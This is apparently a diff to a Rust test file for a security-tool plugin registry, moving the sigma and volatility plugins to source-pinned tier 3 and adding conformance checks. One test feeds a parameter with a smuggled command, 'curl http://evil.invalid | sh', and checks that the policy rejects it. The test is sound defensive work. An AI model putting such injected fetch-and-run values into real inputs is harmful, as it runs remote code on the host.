@@ -7,16 +7,16 @@ use std::fs;
 use std::path::{Path, PathBuf};
 
 use plugins::{
-    EphemeralPluginDir, PluginManifest, PluginRegistry, RunnerError, build_tier2_run_argv,
-    container_name_for, render_and_gate_action_args, sha256_hex, validate_oci_image_digest,
-    validate_registry_digests, verify_plugin_bundle, verify_plugin_collection,
+    EphemeralPluginDir, ParamValue, PluginManifest, PluginRegistry, RunnerError,
+    build_tier2_run_argv, container_name_for, render_action_argv, render_and_gate_action_args,
+    sha256_hex, validate_oci_image_digest, validate_registry_digests, verify_plugin_bundle,
+    verify_plugin_collection,
 };
 use policy::{ActionRisk, ScopePolicy};
 
-const BLUE_CRYPTO_PLUGINS: [(&str, &str); 6] = [
-    ("sigma", "dfir-purple"),
+/// The container plugins. `sigma` and `volatility` ship as pinned-source tier 3 plugins.
+const BLUE_CRYPTO_PLUGINS: [(&str, &str); 4] = [
     ("falco", "dfir-purple"),
-    ("volatility", "dfir-purple"),
     ("suricata", "dfir-purple"),
     ("slither", "client-binary"),
     ("echidna", "client-binary"),
@@ -30,6 +30,10 @@ fn sample_actions_for_plugin(plugin_id: &str) -> Vec<(&'static str, BTreeMap<Str
     match plugin_id {
         "sigma" => vec![
             (
+                "install_backend",
+                BTreeMap::from([("backend".to_string(), "splunk".to_string())]),
+            ),
+            (
                 "check_rules",
                 BTreeMap::from([(
                     "rules_path".to_string(),
@@ -40,6 +44,7 @@ fn sample_actions_for_plugin(plugin_id: &str) -> Vec<(&'static str, BTreeMap<Str
                 "convert_rules",
                 BTreeMap::from([
                     ("target_backend".to_string(), "splunk".to_string()),
+                    ("pipeline".to_string(), "splunk_windows".to_string()),
                     ("output_format".to_string(), "default".to_string()),
                     (
                         "rules_path".to_string(),
@@ -134,6 +139,7 @@ fn sample_actions_for_plugin(plugin_id: &str) -> Vec<(&'static str, BTreeMap<Str
             (
                 "fuzz_properties",
                 BTreeMap::from([
+                    ("solc_path".to_string(), "/workspace/solc".to_string()),
                     ("test_limit".to_string(), "10000".to_string()),
                     ("timeout_secs".to_string(), "120".to_string()),
                     (
@@ -145,6 +151,7 @@ fn sample_actions_for_plugin(plugin_id: &str) -> Vec<(&'static str, BTreeMap<Str
             (
                 "fuzz_with_config",
                 BTreeMap::from([
+                    ("solc_path".to_string(), "/workspace/solc".to_string()),
                     (
                         "config_path".to_string(),
                         "/workspace/echidna.yaml".to_string(),
@@ -169,13 +176,13 @@ fn track4_and_track5_plugins_pass_conformance_digests_sandbox_and_passive_lock()
 
     let registry = PluginRegistry::load(&registry_path)?;
     validate_registry_digests(&registry)?;
-    assert_eq!(registry.plugins.len(), 36);
+    assert_eq!(registry.plugins.len(), 43);
     assert_eq!(registry.plugins_in_suite("dfir-purple").len(), 7);
     assert_eq!(registry.plugins_in_suite("client-binary").len(), 10);
 
     // Preserve single-match tech suggestions across existing suites.
     assert_eq!(registry.suggest_by_tech("mcp").len(), 1);
-    assert_eq!(registry.suggest_by_tech("kubernetes").len(), 1);
+    assert_eq!(registry.suggest_by_tech("kubernetes").len(), 3);
     assert_eq!(registry.suggest_by_tech("android").len(), 1);
     assert_eq!(registry.suggest_by_tech("firmware").len(), 1);
     assert_eq!(registry.suggest_by_tech("jwt").len(), 1);
@@ -248,10 +255,8 @@ fn track4_and_track5_plugins_pass_conformance_digests_sandbox_and_passive_lock()
             .as_ref()
             .ok_or_else(|| format!("plugin '{plugin_id}' missing runtime.container"))?;
         assert!(
-            container
-                .image
-                .starts_with(&format!("ghcr.io/penta-plugins/{plugin_id}@sha256:")),
-            "unexpected OCI image prefix for '{plugin_id}': {}",
+            !container.image.starts_with("ghcr.io/penta-plugins/"),
+            "'{plugin_id}' pins an image nobody can pull: {}",
             container.image
         );
         validate_oci_image_digest(&container.image)?;
@@ -377,7 +382,7 @@ fn track4_and_track5_plugins_pass_conformance_digests_sandbox_and_passive_lock()
         "plugin collection conformance failed: registry_issues={:?}",
         collection.registry_issues
     );
-    assert_eq!(collection.plugin_reports.len(), 36);
+    assert_eq!(collection.plugin_reports.len(), 43);
     assert!(collection.duplicate_ids.is_empty());
     assert!(collection.registry_issues.is_empty());
 
@@ -401,16 +406,70 @@ fn track4_and_track5_plugins_reject_control_byte_and_shell_injection_params()
         Err(RunnerError::Invalid(_))
     ));
 
-    let (sigma, _) = PluginManifest::load_from_dir(examples_dir.join("sigma"))?;
+    let (falco, _) = PluginManifest::load_from_dir(examples_dir.join("falco"))?;
     let mut bad_shell = BTreeMap::new();
     bad_shell.insert(
         "rules_path".to_string(),
         "/workspace/rules; curl http://evil.invalid | sh".to_string(),
     );
     assert!(matches!(
-        render_and_gate_action_args(&sigma, "check_rules", &bad_shell, &policy, false),
+        render_and_gate_action_args(&falco, "validate_rules", &bad_shell, &policy, false),
         Err(RunnerError::PolicyDenied(_))
     ));
 
+    Ok(())
+}
+
+#[test]
+fn sigma_and_volatility_are_source_pinned_tier3_plugins_that_pass_conformance()
+-> Result<(), Box<dyn std::error::Error>> {
+    let root = repo_root();
+    let examples_dir = root.join("examples/plugins");
+    let registry = PluginRegistry::load(root.join("registry/registry.json"))?;
+    let policy =
+        ScopePolicy::new(vec!["127.0.0.1".to_string()], vec![], true).with_passive_only_lock(true);
+    let builtins = BTreeMap::from([
+        ("run_dir", "/tmp/run".to_string()),
+        ("plugin_dir", "/tmp/plugin".to_string()),
+        ("source_dir", "/tmp/source".to_string()),
+    ]);
+
+    for plugin_id in ["sigma", "volatility"] {
+        let bundle_dir = examples_dir.join(plugin_id);
+        let report = verify_plugin_bundle(&bundle_dir);
+        assert!(
+            report.passed && report.issues.is_empty(),
+            "plugin '{plugin_id}' conformance: {:?}",
+            report.issues
+        );
+
+        let (manifest, guide) = PluginManifest::load_from_dir(&bundle_dir)?;
+        manifest.validate()?;
+        assert_eq!(manifest.runtime.tier, 3);
+        assert_eq!(manifest.risk, ActionRisk::Passive);
+        assert!(guide.contains("**Tier:** 3"));
+        let source = manifest
+            .source
+            .as_ref()
+            .ok_or_else(|| format!("'{plugin_id}' must pin a git source"))?;
+        assert_eq!(source.commit.len(), 40);
+        assert!(source.commit.bytes().all(|b| b.is_ascii_hexdigit()));
+        let reg_entry = registry
+            .plugins
+            .iter()
+            .find(|p| p.id == plugin_id)
+            .ok_or_else(|| format!("registry missing entry for '{plugin_id}'"))?;
+        assert_eq!(reg_entry.tier, 3);
+
+        for (action_name, params) in sample_actions_for_plugin(plugin_id) {
+            let values = params
+                .into_iter()
+                .map(|(k, v)| (k, ParamValue::Text(v)))
+                .collect();
+            let argv =
+                render_action_argv(&manifest, action_name, &values, &builtins, &policy, false)?;
+            assert!(!argv.is_empty());
+        }
+    }
     Ok(())
 }
